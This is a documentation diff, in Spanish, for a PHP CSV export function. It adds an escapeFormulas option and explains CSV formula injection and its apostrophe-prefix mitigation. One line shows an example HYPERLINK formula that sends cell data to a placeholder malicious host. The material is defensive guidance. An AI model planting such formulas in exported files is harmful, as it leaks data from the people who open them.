@@ -289,7 +289,8 @@ function arrayToCSVFile(
     $download = true,
     $delimiter = ',',
     $enclosure = '"',
-    $escape = '\\'
+    $escape = '',
+    bool $escapeFormulas = true
 ): bool
 ```
 
@@ -302,7 +303,8 @@ function arrayToCSVFile(
 | `$download` | `bool` | `true` para descargar en el navegador, `false` para guardar en disco local. |
 | `$delimiter` | `string` | Carácter delimitador de campos (por defecto: `','`). |
 | `$enclosure` | `string` | Carácter delimitador de texto (por defecto: `'"'`). |
-| `$escape` | `string` | Carácter de escape (por defecto: `'\\'`). |
+| `$escape` | `string` | Carácter de escape (por defecto: ninguno, como en el estándar RFC 4180). |
+| `$escapeFormulas` | `bool` | `true` (por defecto) neutraliza los textos que una hoja de cálculo ejecutaría como fórmula. |
 
 #### Ejemplo de Uso
 
@@ -317,6 +319,14 @@ $productos = [
 // Descarga directa en formato CSV compatible con Excel
 arrayToCSVFile($productos, 'catalogo_productos.csv');
 ```
+
+#### Fórmulas escondidas en los datos
+
+Un CSV no distingue un texto de una fórmula. Si alguien guarda `=HYPERLINK("http://sitio-malo/?d="&A2,"Ver")` en un campo de texto, la fórmula se activa en la computadora de quien exporta y abre el archivo. Por eso `arrayToCSVFile()` antepone un apóstrofo a los textos que empiezan con `=`, `+`, `-` o `@`: Excel los muestra como texto, con el apóstrofo a la vista. Los números, importes y teléfonos con signo (`-5.20`, `+52 55 1234`) no cambian.
+
+- Si el archivo lo va a leer un programa y no una persona, desactívalo con `escapeFormulas: false` para que los textos salgan idénticos.
+- Si armas un CSV por tu cuenta, usa `csvSafeCell($valor)` en cada celda.
+- Los archivos `.xlsx` (`arrayToXLSXFile()`, `htmlToXLSXFile()` y los botones de exportar) no tienen este problema: cada texto se escribe marcado como texto y nunca como fórmula.
 
 ---
 
